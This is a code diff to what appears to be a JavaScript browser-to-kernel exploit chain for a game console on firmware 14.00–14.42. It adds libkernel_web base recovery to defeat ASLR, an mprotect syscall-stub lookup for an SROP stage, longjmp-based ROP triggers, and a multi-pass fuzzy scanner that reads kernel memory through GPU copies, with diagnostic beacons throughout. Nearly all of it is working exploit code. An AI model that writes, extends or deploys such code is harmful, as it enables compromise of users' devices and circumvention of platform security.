@@ -312,6 +312,15 @@ const GOT_SCAN_SLOTS = 8192;
 const TEXT_END = 0x6ae0000;
 const IMAGE_END = 0x8000000;
 
+// GOT slot (relative to GOT_OFFSET) importing libkernel_web mprotect.
+const mpSlotForFw = (fw) => (fw === '14.00' || fw === '14.10') ? 0x33b8 : (fw === '14.40' || fw === '14.42') ? 0x33d0 : 346 * 8 + 1323 * 8;
+// Fixed libkernel_web RVAs (identical across 14.00-14.42). mprotect is the
+// syscall stub `mov rax, 74; mov r10, rcx; syscall; ret`, so +7 is the
+// generic syscall trampoline used by the SROP stage.
+const LK_ERRNO_RVA = 0xf890;
+const LK_MPROTECT_RVA = 0x1cb80;
+const LK_IMAGE_SPAN = 0xc0000;
+
 function read_got_values(module) {
   const values = new Array(GOT_SCAN_SLOTS).fill(0);
   // Only three GOT pages are needed: longjmp @0x2828 (page 0x2000),
@@ -440,21 +449,49 @@ function resolve_kernel(module) {
     if (off >= 0x3000 && off < 0x4000) return read_qword(gotPage3, off - 0x3000);
     return 0;
   };
-  const allExternal = [];
+  // Collect every GOT value that looks like a shared-library pointer. Do NOT
+  // filter by a numeric "WebKit image" span here: libkernel_web (and other
+  // libraries) can be mapped inside that span by ASLR, which used to drop all
+  // libkernel imports and fail later with NO_MPROTECT_ENTRY.
+  const allLib = [];
   const collectPage = (page, base) => {
     for (let i = 0; i < 512; i++) {
       const value = read_qword(page, i * 8);
-      // Exclude only the actual WebKit image, not the whole 128MB span: another
-      // library (libkernel) can be mapped numerically inside that span.
-      if (in_lib(value) && !(value >= module + 0x4000000 && value < module + 0x7380000)) {
-        allExternal.push({ slot: base + i * 8, value });
-      }
+      if (in_lib(value)) allLib.push({ slot: base + i * 8, value });
     }
   };
   collectPage(gotPage0, 0x0000);
   collectPage(gotPage2, 0x2000);
   collectPage(gotPage3, 0x3000);
-  allExternal.sort((a, b) => a.value - b.value);
+  allLib.sort((a, b) => a.value - b.value);
+
+  // Exact libkernel_web base recovery from fixed GOT slots: errno (slot 0x2950)
+  // and mprotect (mpSlot) are relocations against libkernel_web exports at
+  // fixed RVAs, so (got value - RVA) is the libkernel_web load base. Pick the
+  // anchor whose derived base contains the most GOT imports.
+  const mpSlot = mpSlotForFw(GOT_FW);
+  const mpRaw = read_qword(gotPage3, mpSlot - 0x3000);
+  const pageAligned = (value) => value > 0 && value % 0x1000 === 0;
+  const errnoBase = in_lib(errno_ptr) && pageAligned(errno_ptr - LK_ERRNO_RVA) ? errno_ptr - LK_ERRNO_RVA : 0;
+  const mpBase = in_lib(mpRaw) && pageAligned(mpRaw - LK_MPROTECT_RVA) ? mpRaw - LK_MPROTECT_RVA : 0;
+  let lkBase = 0;
+  let lkFromBase = [];
+  for (const candidate of [errnoBase, mpBase]) {
+    if (!candidate) continue;
+    const entries = allLib.filter((e) => e.value >= candidate && e.value < candidate + LK_IMAGE_SPAN);
+    if (entries.length > lkFromBase.length || (entries.length === lkFromBase.length && candidate === errnoBase && errnoBase === mpBase)) {
+      lkBase = candidate;
+      lkFromBase = entries;
+    }
+  }
+  if (lkFromBase.length < 8) {
+    lkBase = 0;
+    lkFromBase = [];
+  }
+
+  // Legacy value-gap clustering, kept as a fallback for firmware without
+  // measured libkernel_web RVAs.
+  const allExternal = allLib.filter((e) => !(e.value >= module + 0x4000000 && e.value < module + 0x7380000));
   const clusterAround = (slotOffset) => {
     const idx = allExternal.findIndex((e) => e.slot === slotOffset);
     if (idx < 0) return [];
@@ -466,12 +503,22 @@ function resolve_kernel(module) {
   };
   const cluster14 = clusterAround(14 * 8);
   const clusterErrno = clusterAround(0x2950);
-  const lkEntries = clusterErrno.length ? clusterErrno : cluster14;
+  const lkEntries = lkFromBase.length ? lkFromBase : clusterErrno.length ? clusterErrno : cluster14;
   const lk_entry = lkEntries.length ? lkEntries[0].value : 0;
+
+  // Resolve mprotect independently of cluster membership. If its GOT slot is
+  // still an unresolved PLT stub on 14.40/14.42 (measured RVAs only), fall
+  // back to libkernel_web base + the fixed mprotect syscall-stub RVA.
+  let mpEntry = null;
+  if (in_lib(mpRaw) && (!lkBase || (mpRaw >= lkBase && mpRaw < lkBase + LK_IMAGE_SPAN))) {
+    mpEntry = { slot: mpSlot, value: mpRaw };
+  } else if (lkBase && (GOT_FW === '14.40' || GOT_FW === '14.42')) {
+    mpEntry = { slot: mpSlot, value: lkBase + LK_MPROTECT_RVA };
+  }
   const lj_delta = longjmp_fn - setjmp_fn;
   beacon(
     'LK-TARGETED',
-    `errno=0x${hex64(errno_ptr)}|str=0x${hex64(strerror_ptr)}|c14=${cluster14.length}|cE=${clusterErrno.length}|n=${lkEntries.length}|first=0x${hex64(lk_entry)}|last=0x${hex64(lkEntries.length ? lkEntries[lkEntries.length - 1].value : 0)}|setjmp=0x${hex64(setjmp_fn)}|longjmp=0x${hex64(longjmp_fn)}|delta=0x${hex64(lj_delta)}`,
+    `errno=0x${hex64(errno_ptr)}|str=0x${hex64(strerror_ptr)}|c14=${cluster14.length}|cE=${clusterErrno.length}|n=${lkEntries.length}|base=0x${hex64(lkBase)}|fromBase=${lkFromBase.length}|mpRaw=0x${hex64(mpRaw)}|mpBase=0x${hex64(mpBase)}|first=0x${hex64(lk_entry)}|last=0x${hex64(lkEntries.length ? lkEntries[lkEntries.length - 1].value : 0)}|setjmp=0x${hex64(setjmp_fn)}|longjmp=0x${hex64(longjmp_fn)}|delta=0x${hex64(lj_delta)}`,
   );
   beacon(
     'GOT-SLOTS',
@@ -489,6 +536,9 @@ function resolve_kernel(module) {
     // Lowest libkernel text pointer in the import cluster:
     syscall_wrapper: lk_entry + 7,
     lkEntries,
+    mpEntry,
+    mpRaw,
+    lkBase,
     // No trusted 14.20 errno/notify symbols yet; userland helpers must not call these until measured.
     errno_fn: 0,
     notify_fn: 0,
@@ -785,9 +835,10 @@ async function boot_native_stage(handoff) {
     // the setjmp/longjmp slots) is present in every run with a KASLR-stable
     // page offset (0xb80). 14.00 libkernel stubs keep syscall at +7 (the
     // 7-byte mov rax,imm32 prefix, per the verified lk_umtx_op stub note).
-    const mpSlot = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x33b8 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x33d0 : 346 * 8 + 1323 * 8; // 0x3428 mprotect (14.22)
-    const mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
-    if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY');
+    const mpSlot = mpSlotForFw(GOT_FW);
+    let mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
+    if (!mpEntry) mpEntry = targets.mpEntry;
+    if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY|b=0x' + hex64(targets.lkBase) + '|raw=0x' + hex64(targets.mpRaw) + '|n=' + targets.lkEntries.length);
 
     // Direct SROP via the generic syscall trampoline: invoke syscall 417
     // (sigreturn) with RDI pointing at a fake ucontext in the stage. If the
@@ -8745,8 +8796,109 @@ return;
     const p12fdPgSum = p12fdPayPages.length
       ? p12fdPayPages.map((i) => `p${i}=${p12fdAll[i].pays}/${p12fdAll[i].ptrs}/${p12fdAll[i].nz.toString(16)}/${p12fdAll[i].qoff8.toString(16)}`).join(',')
       : `none|pages=${p12fdAll.length}|firstAll=` + p12fdAll.slice(0, 128).map((s, i) => `${i}:${s.pays}/${s.ptrs}/${s.nz.toString(16)}/${s.qoff8.toString(16)}`).join(',');
-    const p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
+    let p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
       filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
+
+    // ── 14.42 fuzzy fallback (adapted from upstream PR #96) ─────────────
+    // On 14.40/14.42 the exact PAY0/PAY1 signature may differ from earlier
+    // firmware (struct layout or initialisation values changed). When the
+    // precise scan finds nothing, re-scan promising pages with relaxed match
+    // strategies and emit diagnostics instead of failing immediately.
+    if (p12fdEntries.length === 0 && (GOT_FW === '14.42' || GOT_FW === '14.40')) {
+      const fuzzyPages = [];
+      for (let i = 0; i < p12fdAll.length && fuzzyPages.length < 16; i++) {
+        const s = p12fdAll[i];
+        if (s && s.ptrs > 0 && s.pays === 0) fuzzyPages.push(i);
+      }
+      if (fuzzyPages.length > 0) {
+        // Dump the first 128 bytes of up to 4 fuzzy pages for offline analysis.
+        const diagParts = [];
+        for (let d = 0; d < Math.min(fuzzyPages.length, 4); d++) {
+          const pi = fuzzyPages[d];
+          p12_setup_gpu_copy(p12fdPageVa(pi), 0x80); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const bytes = [];
+          for (let b = 0; b < 0x80; b++) {
+            bytes.push(stage_view.getUint8(p12_dst_off + b).toString(16).padStart(2, '0'));
+          }
+          diagParts.push(`p${pi}=` + bytes.join(''));
+        }
+        beacon('P12FD_FUZZY_DIAG', `fw=${GOT_FW}|` + diagParts.join('|'));
+        flush_beacons();
+        try { logger.info('P12FD_FUZZY_DIAG|' + diagParts.join('|')); } catch (ignore) {}
+
+        // Multi-pass fuzzy scanner:
+        //   pass 0 - PAY0 hi16=0x0200, lo32=0xffffffff; PAY1 hi16=0x0400
+        //   pass 1 - same, struct shifted +8 bytes (PAY0 at off+0x10, PAY1 at off+0x18)
+        //   pass 2 - broader PAY0 hi16 0x0200..0x02ff, PAY1 hi16 0x0400..0x04ff
+        //   pass 3 - kernel-pointer heuristic: q0=kptr, q8=small-int, q10=kptr
+        const p12fdFuzzyScan = (base, pass) => {
+          let pays = 0, sampleOff = -1, sampleQ0 = 0n;
+          const payOff8  = pass === 1 ? 0x10 : 8;
+          const payOff10 = pass === 1 ? 0x18 : 0x10;
+          for (let off = 0; off + Math.max(payOff10, payOff8) + 8 <= 0x1000; off += 8) {
+            const q0lo = stage_view.getUint32(base + off, true);
+            const q0hi = stage_view.getUint32(base + off + 4, true);
+            const q8lo = stage_view.getUint32(base + off + payOff8, true);
+            const q8hi = stage_view.getUint32(base + off + payOff8 + 4, true);
+            const q10lo = stage_view.getUint32(base + off + payOff10, true);
+            const q10hi = stage_view.getUint32(base + off + payOff10 + 4, true);
+
+            let ok = false;
+            if (pass <= 1) {
+              const pay0HiMatch = (q8hi & 0xFFFF0000) === 0x02000000;
+              const pay0LoMatch = q8lo === 0xffffffff;
+              const pay1HiMatch = (q10hi & 0xFFFF0000) === 0x04000000;
+              ok = pay0HiMatch && pay0LoMatch && pay1HiMatch;
+            } else if (pass === 2) {
+              const pay0Hi = q8hi & 0xFFFF0000;
+              const pay1Hi = q10hi & 0xFFFF0000;
+              const pay0HiOk = pay0Hi >= 0x02000000 && pay0Hi <= 0x02FF0000;
+              const pay0LoOk = q8lo === 0xffffffff;
+              const pay1HiOk = pay1Hi >= 0x04000000 && pay1Hi <= 0x04FF0000;
+              ok = pay0HiOk && pay0LoOk && pay1HiOk;
+            } else if (pass === 3) {
+              const q0kptr = q0hi >= 0xffff8000 && !(q0hi === 0xffffffff && q0lo === 0xffffffff);
+              const q8small = q8hi === 0 && q8lo <= 0x1000;
+              const q10kptr = q10hi >= 0xffff8000 && !(q10hi === 0xffffffff && q10lo === 0xffffffff);
+              ok = q0kptr && q8small && q10kptr;
+            }
+            if (ok && q0hi >= 0xffff8000 && !(q0hi === 0xffffffff && q0lo === 0xffffffff)) {
+              pays++;
+              if (sampleOff < 0) {
+                sampleOff = off;
+                sampleQ0 = BigInt(q0lo) | (BigInt(q0hi) << 32n);
+              }
+            }
+          }
+          return { pays, sampleOff, sampleQ0 };
+        };
+
+        // Try each pass on the fuzzy pages; stop at the first pass that finds hits.
+        for (let pass = 0; pass < 4 && p12fdPayPages.length === 0; pass++) {
+          for (const pi of fuzzyPages) {
+            p12_setup_gpu_copy(p12fdPageVa(pi), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+            p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+            const fs = p12fdFuzzyScan(p12_dst_off, pass);
+            if (fs.pays > 0 && fs.sampleOff >= 0 && fs.sampleQ0 > 0n) {
+              p12fdAll[pi].pays = fs.pays;
+              p12fdAll[pi].sampleOff = fs.sampleOff;
+              p12fdAll[pi].sampleQ0 = fs.sampleQ0;
+              p12fdAll[pi].sample = 'fuzzy-p' + pass;
+              p12fdPayPages.push(pi);
+              beacon('P12FD_FUZZY_HIT', `pass=${pass}|p=${pi}|off=0x${fs.sampleOff.toString(16)}|q0=0x${fs.sampleQ0.toString(16)}|pays=${fs.pays}`);
+              try { logger.info(`P12FD_FUZZY_HIT pass=${pass} p=${pi} off=0x${fs.sampleOff.toString(16)} q0=0x${fs.sampleQ0.toString(16)} pays=${fs.pays}`); } catch (ignore) {}
+            }
+          }
+        }
+        flush_beacons();
+
+        // Rebuild the entries list with any fuzzy hits included.
+        p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
+          filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
+      }
+    }
+
     if (p12fdEntries.length === 0) {
       verdict(`P12FD_ENTRY_MISS|${p12fdPgSum}`, 'fail');
       return;
